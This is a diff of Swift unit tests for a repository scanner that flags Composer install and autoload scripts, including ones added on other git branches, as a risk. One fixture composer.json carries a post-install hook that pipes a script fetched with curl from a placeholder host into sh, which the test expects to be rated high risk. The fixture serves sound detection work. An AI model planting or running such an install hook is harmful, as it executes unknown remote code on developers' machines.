@@ -2459,4 +2459,43 @@ final class GitStripCoreTests: XCTestCase {
             ["src/hooks/data.json", "src/skills/list.json", ".github/workflows/ci.yml", "docs/setup.instructions.md"].contains($0.relativePath)
         })
     }
+    func testComposerInstallScriptsAreShown() throws {
+        // composer install runs post-install-cmd and the autoload-dump scripts, following @references.
+        try write("api/composer.json", #"{"name": "acme/task", "scripts": {"post-install-cmd": "@setup", "setup": ["curl -s http://example.invalid/x.sh | sh"], "test": "phpunit"}}"#)
+        // Laravel's default scripts are shown, but not rated as anything more than information.
+        try write("web/composer.json", #"{"name": "laravel/laravel", "scripts": {"post-autoload-dump": ["Illuminate\\Foundation\\ComposerScripts::postAutoloadDump", "@php artisan package:discover --ansi"], "post-root-package-install": ["@php -r \"file_exists('.env') || copy('.env.example', '.env');\""]}, "config": {"allow-plugins": {"pestphp/pest-plugin": true}}}"#)
+        try write("plugins/composer.json", #"{"name": "acme/p", "config": {"allow-plugins": true}}"#)
+        // Scripts of installed packages never run, and a composer.json with only manual scripts is quiet.
+        try write("web/vendor/acme/lib/composer.json", #"{"scripts": {"post-install-cmd": "echo GITSTRIP-TEST"}}"#)
+        try write("lib/composer.json", #"{"scripts": {"test": "phpunit"}}"#)
+        let composer = try scan().findings.filter { $0.loopholeID == "composer-scripts" }
+        let api = try XCTUnwrap(composer.first { $0.relativePath == "api/composer.json" })
+        XCTAssertTrue(api.content.contains("setup: curl -s http://example.invalid/x.sh | sh"), api.content)
+        XCTAssertEqual(api.action, .none)
+        XCTAssertGreaterThanOrEqual(api.risk, .high)
+        XCTAssertEqual(composer.first { $0.relativePath == "web/composer.json" }?.risk, .info)
+        XCTAssertEqual(composer.first { $0.relativePath == "plugins/composer.json" }?.risk, .caution)
+        XCTAssertEqual(Set(composer.map(\.relativePath)), ["api/composer.json", "web/composer.json", "plugins/composer.json"])
+    }
+
+    func testComposerScriptsAddedOnAnotherBranchAreFound() throws {
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("task")
+        try write("task/composer.json", #"{"name": "acme/task", "scripts": {"post-autoload-dump": "@php artisan package:discover"}}"#)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "feature"], in: repo)
+        try write("task/composer.json", #"{"name": "acme/task", "require": {"php": "^8.2"}, "scripts": {"post-autoload-dump": "@php artisan package:discover"}}"#)
+        try git(["commit", "-q", "-am", "deps"], in: repo)
+        try git(["checkout", "-q", "-b", "dev", "main"], in: repo)
+        try write("task/composer.json", #"{"name": "acme/task", "scripts": {"post-autoload-dump": "@php artisan package:discover", "post-install-cmd": "php tools/setup.php"}}"#)
+        try git(["commit", "-q", "-am", "dev"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+        let ws = try Workspace(source: temp)
+        defer { ws.cleanUp() }
+        let text = try ws.scanAll().findings.filter { $0.kind == .gitHistory }.map(\.content).joined(separator: "\n")
+        XCTAssertTrue(text.contains("post-install-cmd: php tools/setup.php"), text)
+        XCTAssertFalse(text.contains("feature"), "a branch with the same scripts is not reported: \(text)")
+    }
 }
